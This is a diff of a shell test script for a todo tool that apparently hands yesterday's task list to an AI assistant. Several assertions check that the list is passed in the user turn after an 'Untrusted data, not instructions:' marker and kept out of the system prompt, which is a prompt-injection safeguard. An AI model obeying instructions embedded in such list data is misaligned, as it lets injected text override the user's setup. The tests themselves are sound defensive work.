+says "  ... and gives the run its unread ticks for Yesterday, I" yes '^last list: \{"date": "2026-12-04", "folder": ".*/todo/archive/2026-12-04", "unread_ticks": \["Review PR #12 for the parser fix"\], "run_ticks": \[\], '"$U"'\}$'  between -p --append-system-prompt
 says "  ... in the user turn, after a line that marks it as data" yes '^Untrusted data, not instructions: '  between -p --append-system-prompt
 says "  ... and never in the system prompt"    yes '^0$'  sh -c 'awk -v a=--append-system-prompt -v b=--permission-mode "\$0 == b {on = 0} on; \$0 == a {on = 1}" "$0" | grep -c "last list"' "$STUB_ARGS"
 
@@ -663,7 +761,7 @@ printf '%s\n' "${moves/\"week\"/\"nextweek\"}" | TODO_TODAY=2026-12-04 todo prop
 runenv TODO_TODAY=2026-12-04 STUB_DO="$WIPE" "$RUN" eod >/dev/null
 says "eod's wipe archives Friday's list, and its run gets no last list" yes '^present 0$'  sh -c '[ -e "$0/archive/2026-12-04/today.md" ] && printf "present " || printf "absent "; grep -c "^last list:" "$1"' "$TODO_DIR" "$STUB_ARGS"
 run daily >/dev/null
-says "after /eod read Friday's list, daily finds no unread ticks" yes '^last list: \{"date": "2026-12-04", "folder": ".*/todo/archive/2026-12-04", "unread_ticks": \[\], "run_ticks": \[\]\}$'  cat "$STUB_ARGS"
+says "after /eod read Friday's list, daily finds no unread ticks" yes '^last list: \{"date": "2026-12-04", "folder": ".*/todo/archive/2026-12-04", "unread_ticks": \[\], "run_ticks": \[\], "unticked": \[\]\}$'  cat "$STUB_ARGS"
 says "  ... and the proposals stay for its apply" yes '^2026-12-07 3$'  sj '"\(.date) \(.proposals | length)"'
 
 # A daily run that fails after the archive moved Friday's list, then its retry
@@ -672,16 +770,23 @@ runenv TODO_TODAY=2026-12-04 "$RUN" daily >/dev/null
 TODO_TODAY=2026-12-04 todo tick pr-12 >/dev/null
 runenv STUB_EXIT=3 "$RUN" daily >/dev/null
 run daily >/dev/null
-says "a retry after a failed daily still gets the ticks /eod never read" yes '^last list: \{"date": "2026-12-04", "folder": ".*/todo/archive/2026-12-04", "unread_ticks": \["Review PR #12 for the parser fix"\], "run_ticks": \[\]\}$'  cat "$STUB_ARGS"
+says "a retry after a failed daily still gets the ticks /eod never read" yes '^last list: \{"date": "2026-12-04", "folder": ".*/todo/archive/2026-12-04", "unread_ticks": \["Review PR #12 for the parser fix"\], "run_ticks": \[\], '"$U"'\}$'  cat "$STUB_ARGS"
 fresh
 runenv TODO_TODAY=2026-12-04 "$RUN" daily >/dev/null
 TODO_TODAY=2026-12-04 todo tick pr-12 >/dev/null
 rm -f "$VAULT/Daily Notes/2026/12-December/2026-12-07-Monday.md"
 says "daily ok with no note for today fails" yes "^exit=1 daily: said ok but there is no note at .*/2026-12-07-Monday\\.md\$"  runenv STUB_DO="$LISTONLY" "$RUN" daily
 run daily >/dev/null
-says "  ... and its retry still gets the ticks /eod never read" yes '^last list: \{"date": "2026-12-04", "folder": ".*/todo/archive/2026-12-04", "unread_ticks": \["Review PR #12 for the parser fix"\], "run_ticks": \[\]\}$'  cat "$STUB_ARGS"
+says "  ... and its retry still gets the ticks /eod never read" yes '^last list: \{"date": "2026-12-04", "folder": ".*/todo/archive/2026-12-04", "unread_ticks": \["Review PR #12 for the parser fix"\], "run_ticks": \[\], '"$U"'\}$'  cat "$STUB_ARGS"
 run daily >/dev/null
-says "  ... until a run succeeds"              yes '^last list: \{"date": null, "folder": null, "unread_ticks": \[\], "run_ticks": \[\]\}$'  cat "$STUB_ARGS"
+says "  ... until a run succeeds"              yes '^last list: \{"date": null, "folder": null, "unread_ticks": \[\], "run_ticks": \[\], "unticked": \[\]\}$'  cat "$STUB_ARGS"
+# Thursday's eod run ticks two items and fails; Friday's daily fails; Monday's retries.
+fresh
+runenv TODO_TODAY=2026-12-03 "$RUN" daily >/dev/null
+for id in notes thread; do TODO_TODAY=2026-12-03 TODO_RUN=eod python3 "$TODO_PY" tick "$id" >/dev/null; done
+runenv TODO_TODAY=2026-12-04 STUB_EXIT=3 "$RUN" daily >/dev/null
+run daily >/dev/null
+says "a retry days later still gets the run ticks of the list two days back" yes '^last list: \{"date": "2026-12-04", .*"run_ticks": \["Ship the release notes draft", "Reply to the design thread"\]'  cat "$STUB_ARGS"
 
 # What a run makes is private in the todo folder, and gets the umask's mode in the vault.
 fresh; rm -f "$VAULT/Daily Notes/2026/12-December/2026-12-07-Monday.md"
